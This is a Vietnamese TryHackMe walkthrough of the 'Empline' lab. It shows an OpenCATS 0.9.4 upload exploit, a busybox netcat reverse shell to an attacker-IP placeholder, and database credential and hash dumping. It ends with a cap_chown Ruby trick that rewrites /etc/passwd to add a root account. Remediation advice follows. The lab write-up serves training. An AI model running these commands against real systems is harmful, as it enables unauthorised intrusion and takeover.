@@ -1,0 +1,170 @@
+---
+title: 'Empline'
+description: 'RCE qua file-upload trên OpenCATS 0.9.4 cho www-data; creds DB dạng cleartext trong config.php và một hash crack được, dùng lại, cho một SSH user; và capability cap_chown trên ruby viết lại /etc/passwd để lên root.'
+date: 2026-03-31
+platform: tryhackme
+room: 'Empline'
+roomUrl: 'https://tryhackme.com/room/empline'
+difficulty: medium
+tags:
+  - 'web'
+  - 'cve'
+  - 'rce'
+  - 'mysql'
+  - 'password-cracking'
+  - 'privesc'
+  - 'linux'
+vulnClasses:
+  - 'unrestricted file upload'
+  - 'cleartext database credentials'
+  - 'password reuse'
+  - 'linux capability privilege escalation'
+translation: done
+draft: false
+---
+
+## **TryHackMe: Empline — OpenCATS RCE, creds DB dùng lại, và cap_chown trên ruby để lên root**
+
+_Một walkthrough cho phòng "Empline" của TryHackMe: một job portal OpenCATS ẩn gục trước một RCE file-upload công khai, file config của nó trao ra thông tin đăng nhập database, một hash crack được lại được dùng lại cho SSH, và box kết thúc bằng một privesc Linux-capability bất thường —_ _`ruby`_ _mang_ _`cap_chown`_ _cho phép ta viết lại_ _`/etc/passwd`\*\*._
+
+> Empline là máy huấn luyện được cấp phép trên TryHackMe; mọi thao tác ở đây đều thực hiện trên một mục tiêu luyện tập hợp pháp. Thông tin đăng nhập, hash và flag được che — các giá trị `<redacted>` hoặc `THM{<redacted>}` là thật trên máy nhưng được giữ kín ở đây.
+
+---
+
+### **TL;DR — toàn bộ chuỗi**
+
+<Callout type="tldr">
+
+Một vhost `job.empline.thm` chạy **OpenCATS 0.9.4** → một exploit công khai (EDB-50585) upload một payload PHP qua tính năng career-portal để **RCE không cần xác thực** dưới `www-data` → `config.php` lưu **creds DB dạng cleartext** → dump bảng `user` và crack hash MD5 của **george** → cùng mật khẩu đó cho george đăng nhập SSH (user flag) → `/usr/local/bin/ruby` mang capability **`cap_chown`** → một dòng Ruby `File#chown` khiến `/etc/passwd` thuộc sở hữu của george → thêm một **tài khoản uid-0** và `su` vào nó → **root**.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-ip>
+```
+
+Ba dịch vụ:
+
+```text
+22/tcp    OpenSSH 7.6p1
+80/tcp    Apache 2.4.29  (title: Empline)
+3306/tcp  MariaDB 10.1.48
+```
+
+Web root trỏ tới một site tuyển dụng. Thêm `job.empline.thm` vào file hosts lộ ra một bản cài **OpenCATS** (applicant tracking) — bề mặt tấn công thật.
+
+### **Điểm yếu: một OpenCATS cũ, và một capability ở nơi không nên có**
+
+Hai lỗi độc lập gánh cả box. Foothold là một OpenCATS file-upload RCE đã biết; root là một Linux file capability gán sai.
+
+<Callout type="insight">
+
+**File capability** của Linux vốn là một con dao mổ — một lát quyền root cấp cho một binary thay vì setuid đầy đủ. Nhưng `/usr/local/bin/ruby` ở đây giữ `cap_chown+ep`, cho phép _bất kỳ_ ai chạy nó thay đổi quyền sở hữu của _bất kỳ_ file nào. Cấp `cap_chown` cho một trình thông dịch đa dụng nghĩa là bạn đã trao quyền "viết lại hệ thống tùy thích": một script Ruby hai dòng chown `/etc/passwd` về chính mình, và từ đó một tài khoản uid-0 chỉ cách một lần sửa text.
+
+</Callout>
+
+### **Bước 1 — OpenCATS 0.9.4 file-upload RCE → www-data**
+
+```text
+searchsploit opencats           # OpenCATS 0.9.4 - Remote Code Execution -> 50585.sh
+./50585.sh http://job.empline.thm
+# [+] Version detected: 0.9.4
+# [+] Jobs found! Using job id 1
+# [+] Payload <rand>.php uploaded!
+# [+] Got shell! :D  -> uid=33(www-data)
+```
+
+Exploit lạm dụng upload attachment của career-portal để thả một file PHP dưới web root, rồi gọi nó. Đổi webshell hạn chế lấy một reverse shell đàng hoàng rồi ổn định:
+
+```text
+busybox nc $ATTACKER_IP 4444 -e /bin/bash
+# then: python3 -c 'import pty;pty.spawn("/bin/bash")'
+```
+
+### **Bước 2 — creds DB cleartext → crack george**
+
+OpenCATS lưu login database dạng cleartext trong `config.php`:
+
+```text
+cat /var/www/opencats/config.php
+# define('DATABASE_USER', 'james');
+# define('DATABASE_PASS', '<redacted>');
+```
+
+Đăng nhập MariaDB và dump các user của ứng dụng:
+
+```text
+mysql -u james -p        # password from config.php
+MariaDB> select user_name,password from opencats.user;
+# admin  | <md5-hash>
+# george | <md5-hash>
+# james  | <md5-hash>
+```
+
+Hash MD5 của george crack được offline; mật khẩu thu được là bước pivot.
+
+### **Bước 3 — dùng lại mật khẩu cho SSH (user flag)**
+
+```text
+ssh george@$IP            # george / <redacted>  (same as the cracked app password)
+george@empline:~$ cat user.txt
+# <redacted>
+```
+
+### **Bước 4 — root qua** **`cap_chown`** **trên ruby**
+
+`sudo -l` là ngõ cụt và danh sách SUID không có gì đặc biệt, nhưng một lần quét capability thì khác:
+
+```text
+getcap -r / 2>/dev/null
+# /usr/local/bin/ruby = cap_chown+ep
+```
+
+Dùng capability đó để chiếm quyền sở hữu `/etc/passwd`, rồi thêm một tài khoản tương đương root:
+
+```text
+cat > m3.rb <<'EOF'
+file = File.new("/etc/passwd","r")
+file.chown(1002,1002)        # 1002 = george's uid/gid
+EOF
+ruby m3.rb                   # /etc/passwd is now writable by george
+
+# create a password hash, then append a uid-0 line
+mkpasswd -m SHA-512 '<redacted>'      # -> $6$... (hash redacted)
+printf 'sang:<redacted-hash>:0:0:root:/root:/bin/bash\n' >> /etc/passwd
+
+su sang
+root@empline:~# cat /root/root.txt
+# <redacted>
+```
+
+### **Mức độ ảnh hưởng**
+
+<Callout type="critical">
+
+**Nghiêm trọng — RCE không cần xác thực dẫn tới root.** Upload của OpenCATS là thực thi mã từ xa, trước xác thực (\~**CVSS 3.1 9.8**, `AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`). `cap_chown` trên `ruby` sau đó là local root trực tiếp: sở hữu `/etc/passwd` là sở hữu cả máy. Creds DB cleartext và một mật khẩu dùng lại, crack được, gắn hai nửa lại với nhau.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+1. **Vá/thay OpenCATS 0.9.4** và siết handler upload về một thư mục không thực thi được, kiểm tra type nghiêm ngặt — exploit dựa vào việc thả một file `.php` dưới web root.
+2. **Không bao giờ cấp capability cho trình thông dịch đa dụng.** `cap_chown` trên `ruby` (hay python/perl) tương đương root. Gỡ nó (`setcap -r`) và chỉ cấp capability cho các binary hẹp, đã được kiểm toán.
+3. **Giữ creds DB ngoài config world-readable** nơi một web RCE có thể đọc, và cấp cho DB user của app quyền tối thiểu.
+4. **Đừng dùng lại mật khẩu** giữa database của app và tài khoản OS; hash mật khẩu app bằng một KDF hiện đại, không phải MD5 trần.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **Luôn chạy** **`getcap -r /`\*\***.\*\* Capability giấu các privesc mà danh sách SUID và `sudo -l` không bao giờ hiện — `cap_chown`, `cap_setuid`, `cap_dac_override` trên một trình thông dịch đều là kết thúc.
+- **File config của app là kho credential.** Thứ đầu tiên một web RCE nên đọc là config của chính app; mật khẩu DB dùng lại mở các tài khoản OS.
+- **Sở hữu** **`/etc/passwd`** **là sở hữu root.** Quyền ghi (qua chown ở đây) cho phép bạn tạo một user uid-0 chỉ trong một dòng.
+- **Exploit công khai vẫn cần xác nhận version.** Fingerprint OpenCATS đúng 0.9.4 là thứ biến EDB-50585 thành một phát ăn ngay.
+
+Cảm ơn bạn đã đọc. Empline ghép một web RCE kinh điển với một privesc capability hiếm gặp — một lời nhắc rằng `cap_chown` trên nhầm binary cũng chí tử như một setuid shell.
